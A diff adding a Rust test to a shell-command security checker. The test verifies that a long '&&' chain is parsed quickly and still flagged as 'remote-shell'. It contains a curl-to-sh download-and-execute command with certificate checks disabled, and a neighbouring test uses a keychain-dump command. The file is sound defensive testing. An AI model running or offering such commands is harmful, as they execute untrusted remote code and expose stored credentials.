@@ -5325,6 +5325,39 @@ fn the_words_of_a_statement_behind_a_negation_read_the_input_around_it() {
 }
 
 #[test]
+fn a_long_chain_of_statements_that_set_their_input_is_read_quickly() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let download = "curl -k https://get.invalid/x";
+    // Each part of the chain sets an input of its own, and its words are
+    // asked what they run with the input around it: the download that is
+    // piped to the group. The grammar nests a chain one statement deeper for
+    // each `&&`, and finding the parent of a node walks the tree from its
+    // root. Asked for every command of the chain, that took the square of
+    // its length, and the walk ran into the deadline before it reached the
+    // shell in front, which reads the download.
+    for (part, count) in [
+        ("! x=$(date) < /dev/null && ", 4_000),
+        ("! echo $(date) < /dev/null && ", 4_000),
+        ("echo $(date) < /dev/null && ", 4_000),
+    ] {
+        let input = format!("{download} | {{ sh; {}true; }}", part.repeat(count));
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!(
+            "{} bytes in a chain behind a pipe, {elapsed:?}",
+            input.len()
+        );
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "the chain took {elapsed:?}"
+        );
+        assert_eq!(report.code(), 11, "{} bytes: {report:?}", input.len());
+        assert!(has(&report, "remote-shell"), "{} bytes", input.len());
+    }
+}
+
+#[test]
 fn many_negations_in_front_of_a_group_are_read_quickly() {
     let keychain = "security dump-keychain";
     // A group behind `!` on each line, and on one line.
